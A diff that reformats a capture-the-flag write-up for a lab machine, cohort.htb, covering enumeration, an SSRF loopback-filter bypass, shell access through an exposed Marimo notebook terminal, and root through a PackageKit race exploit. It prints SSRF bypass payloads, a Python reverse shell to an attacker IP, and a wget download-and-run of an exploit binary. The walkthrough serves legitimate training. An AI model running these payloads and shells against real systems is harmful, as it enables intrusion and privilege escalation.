@@ -1,8 +1,16 @@
-1. Reconnaissance
-1.1 Port Scanning
-Command
+# Enumeration
+
+## Nmap Scan
+
+Performed a full TCP port scan with service and version detection.
+
+```bash
 nmap -sVC -T4 -p- 10.129.3.253
-Results
+```
+
+### Results
+
+```text
 PORT    STATE SERVICE  VERSION
 22/tcp  open  ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13.18
 80/tcp  open  http     nginx 1.24.0 (Ubuntu)
@@ -11,166 +19,268 @@ PORT    STATE SERVICE  VERSION
 ssl-cert:
 CN = cohort.htb
 SAN = cohort.htb, *.cohort.htb
-Findings
-SSH available
-HTTP/HTTPS running nginx
-Wildcard SSL certificate suggests additional virtual hosts/subdomains
-1.2 Configure Local DNS Resolution
+```
+
+### Findings
+
+* SSH service available
+* HTTP and HTTPS served by nginx
+* Wildcard SSL certificate indicates additional virtual hosts may exist
+
+---
+
+# Configure Local DNS
+
+Add the hostname to `/etc/hosts`.
+
+```bash
 echo "10.129.3.253 cohort.htb" | sudo tee -a /etc/hosts
+```
 
-Purpose:
+This allows:
 
-Resolve cohort.htb
-Allow HTTPS certificate validation
-2. Web Enumeration
-2.1 Directory Enumeration
-Initial Scan
+* Proper hostname resolution
+* Valid HTTPS certificate matching
+
+---
+
+# Web Enumeration
+
+## Directory Enumeration
+
+Initial directory brute-force:
+
+```bash
 gobuster dir \
 -u https://cohort.htb \
 -w /usr/share/wordlists/dirb/common.txt \
 -k
-Observation
+```
 
-The application is a Single Page Application (SPA).
+### Observation
 
-Every unknown route returned:
+The application behaves as a **Single Page Application (SPA)**.
 
-200 OK
-908 bytes
-Filter Wildcard Responses
+Every unknown path returned:
+
+* HTTP 200
+* Response size: **908 bytes**
+
+Because of wildcard responses, filter by length.
+
+```bash
 gobuster dir \
 -u https://cohort.htb \
 -w /usr/share/wordlists/dirb/common.txt \
 -k \
 --exclude-length 908
-Discovered Endpoints
+```
+
+### Discovered Endpoints
+
+```
 /api
 /assets
 /status (403)
-2.2 API Enumeration
-Enumerate API
+```
+
+---
+
+# API Enumeration
+
+Enumerate the API.
+
+```bash
 gobuster dir \
 -u https://cohort.htb/api \
 -w /usr/share/wordlists/dirb/common.txt \
 -k \
 --exclude-length 47
-Result
+```
+
+### Result
+
+```
 /health
-Verify
+```
+
+Verify the endpoint.
+
+```bash
 curl -k https://cohort.htb/api/health
+```
 
-Response
+Response:
 
+```json
 {
   "ok": true,
   "service": "cohort-insights"
 }
-3. SSRF Discovery
-3.1 Identify the SSRF Endpoint
+```
+
+---
+
+# SSRF Discovery
+
+## Locate the Vulnerable Endpoint
 
 Discovered endpoint:
 
+```
 POST /api/validate
-Test Request
+```
+
+Initial request:
+
+```bash
 curl -k -X POST https://cohort.htb/api/validate \
 -H "Content-Type: application/json" \
 -d '{"url":"http://127.0.0.1"}'
+```
 
-Response
+Response:
 
+```json
 {
-    "ok": false,
-    "message": "Internal or loopback addresses are not permitted."
+  "ok": false,
+  "message": "Internal or loopback addresses are not permitted."
 }
-Analysis
+```
 
-The endpoint performs server-side HTTP requests but blocks localhost.
+The endpoint performs server-side HTTP requests but blocks localhost access.
 
-3.2 Loopback Filter Bypass
+---
 
-The filter only checked for the literal string:
+## Bypass the Loopback Filter
 
-127.0.0.1
+The validation only checked the literal string `127.0.0.1` without normalizing IP representations.
 
-It did not normalize IP addresses.
+Successful bypasses included:
 
-Successful Payloads
-0.0.0.0
+### 0.0.0.0
+
+```bash
 curl -k -X POST https://cohort.htb/api/validate \
 -H "Content-Type: application/json" \
 -d '{"url":"http://0.0.0.0"}'
-Shortened IPv4
--d '{"url":"http://127.1"}'
-URL Encoding
--d '{"url":"http://127%2E0%2E0%2E1"}'
-Response
+```
+
+### Shortened IPv4
+
+```json
+{
+"url":"http://127.1"
+}
+```
+
+### URL Encoding
+
+```json
+{
+"url":"http://127%2E0%2E0%2E1"
+}
+```
+
+Response:
+
+```json
 {
   "ok": true,
-  "fetched_status":200,
-  "message":"Source reachable."
+  "fetched_status": 200,
+  "message": "Source reachable."
 }
+```
 
 The SSRF protection was successfully bypassed.
 
-4. Internal Service Discovery
+---
 
-Using SSRF to access:
+# Internal Service Discovery
 
-http://0.0.0.0/status
+Using SSRF, request the protected endpoint.
+
+```bash
 curl -k -X POST https://cohort.htb/api/validate \
 -H "Content-Type: application/json" \
 -d '{"url":"http://0.0.0.0/status"}'
+```
 
-Response exposed nginx upstream configuration:
+Response:
 
+```json
 {
   "upstreams": [
     {
-      "host":"cohort.htb"
+      "host": "cohort.htb"
     },
     {
-      "target":"127.0.0.1:5000"
+      "target": "127.0.0.1:5000"
     },
     {
-      "host":"nb-1be3782a8afd3ad5.cohort.htb",
-      "target":"127.0.0.1:8888"
+      "host": "nb-1be3782a8afd3ad5.cohort.htb",
+      "target": "127.0.0.1:8888"
     }
   ]
 }
-Internal Virtual Host
+```
+
+An internal virtual host was disclosed:
+
+```
 nb-1be3782a8afd3ad5.cohort.htb
+```
 
-Add it locally:
+Add it locally.
 
+```bash
 echo "10.129.3.253 nb-1be3782a8afd3ad5.cohort.htb" | sudo tee -a /etc/hosts
-5. Initial Access
-5.1 Identify the Notebook Service
+```
 
-The internal vhost was running:
+---
 
-Marimo Notebook
+# Initial Access
+
+## Identify the Notebook Service
+
+The leaked virtual host exposed a **Marimo Notebook** instance.
 
 A vulnerable version exposed:
 
+```
 /terminal/ws
+```
 
-Affected by:
+The service was affected by **CVE-2026-39987**, allowing unauthenticated WebSocket terminal access.
 
-CVE-2026-39987
+---
 
-Unauthenticated WebSocket terminal access.
+## Connect to the WebSocket Terminal
 
-5.2 Connect to the Terminal
+```bash
 websocat -k \
 wss://nb-1be3782a8afd3ad5.cohort.htb/terminal/ws
+```
 
 Result:
 
+```
 Shell as user: marimo
-5.3 Obtain a Stable Reverse Shell
-Listener
+```
+
+---
+
+## Obtain a Stable Reverse Shell
+
+### Start a Listener
+
+```bash
 nc -lvnp 4444
-Reverse Shell
+```
+
+### Execute Reverse Shell
+
+```bash
 python3 -c "import pty,socket,os;
 s=socket.socket();
 s.connect(('10.10.16.162',4444));
@@ -178,113 +288,179 @@ os.dup2(s.fileno(),0);
 os.dup2(s.fileno(),1);
 os.dup2(s.fileno(),2);
 pty.spawn('/bin/bash')"
-Stabilization
+```
+
+### Stabilize the Shell
+
+```bash
 python3 -c 'import pty;pty.spawn("/bin/bash")'
 export TERM=xterm
+
 Ctrl + Z
+
 stty raw -echo
+
 fg
-6. User Flag
+```
+
+---
+
+# User Flag
+
+```bash
 cat /home/marimo/user.txt
+```
+
+```
 3353063c39bb6118bc6ddc12ba7393dc
-7. Privilege Escalation
-7.1 Enumerate Installed Packages
+```
+
+---
+
+# Privilege Escalation
+
+## Enumerate PackageKit
+
+```bash
 dpkg -l | grep packagekit
+```
 
-Output
+Output:
 
+```text
 hi packagekit 1.2.8-2ubuntu1.2
+```
 
-Observation:
-
-Package is held (hi)
-Deliberately pinned vulnerable version
+The package was intentionally pinned to a vulnerable version.
 
 Associated vulnerability:
 
-CVE-2026-41651
+**CVE-2026-41651**
 
-PackageKit TOCTOU race condition.
+A PackageKit TOCTOU race condition leading to privilege escalation.
 
-7.2 Prepare the Exploit
-CVE-2026-41651
+---
 
-7.3 Transfer the Exploit
+## Transfer the Exploit
 
-Attacker
+### Attacker Machine
 
+```bash
 python3 -m http.server 8080
+```
 
-Target
+### Target Machine
 
+```bash
 wget http://10.10.16.162:8080/exploit \
 -O /tmp/exploit
 
 chmod +x /tmp/exploit
+```
 
-7.4 Execute
+---
+
+## Execute the Exploit
+
+```bash
 /tmp/exploit
+```
 
-Expected output
+Expected output:
 
+```
 SUCCESS — SUID bash created
+```
 
-The authentication error appears afterwards:
+A subsequent authentication error (`PK error 48`) is expected because the race condition succeeds before authorization completes.
 
-PK error 48
+---
 
-This is expected because the race condition succeeds before the authorization completes.
+# Root Access
 
-8. Root Access
+Execute the generated SUID bash.
 
-Run the generated SUID bash:
-
+```bash
 /tmp/.suid_bash -p
+```
 
-Verify:
+Verify privileges.
 
+```bash
 whoami
+```
+
+Output:
+
+```
 root
+```
 
-Retrieve root flag:
+Retrieve the root flag.
 
+```bash
 cat /root/root.txt
+```
 
-0. Attack Chain
+---
+
+# Attack Chain
+
+```text
 Nmap
-        │
-        ▼
+ │
+ ▼
 Web Enumeration
-        │
-        ▼
-/api/validate
-        │
-        ▼
+ │
+ ▼
+POST /api/validate
+ │
+ ▼
 SSRF
-        │
-        ▼
-Bypass localhost filter
-        │
-        ▼
-Access /status
-        │
-        ▼
-Leak internal notebook vhost
-        │
-        ▼
-Marimo WebSocket
-        │
-        ▼
+ │
+ ▼
+Loopback Filter Bypass
+ │
+ ▼
+Access Internal /status
+ │
+ ▼
+Leak Internal Notebook Virtual Host
+ │
+ ▼
+Marimo WebSocket Terminal
+ │
+ ▼
 Shell as marimo
-        │
-        ▼
+ │
+ ▼
 PackageKit Enumeration
-        │
-        ▼
+ │
+ ▼
 CVE-2026-41651
-        │
-        ▼
+ │
+ ▼
 SUID Bash
-        │
-        ▼
+ │
+ ▼
 Root
+```
+
+---
+
+# Summary
+
+| Stage                  | Technique                                  |
+| ---------------------- | ------------------------------------------ |
+| Reconnaissance         | Nmap Service Enumeration                   |
+| Web Enumeration        | Gobuster                                   |
+| Initial Vulnerability  | SSRF                                       |
+| SSRF Bypass            | Alternate Loopback Address                 |
+| Information Disclosure | Internal Nginx Upstream Leak               |
+| Initial Access         | Marimo WebSocket Terminal (CVE-2026-39987) |
+| Privilege Escalation   | PackageKit TOCTOU Race (CVE-2026-41651)    |
+| Final Impact           | Root Shell                                 |
+
+---
+
+**Thanks for reading! If you found this write-up helpful, feel free to ⭐ the repository and share your feedback.**
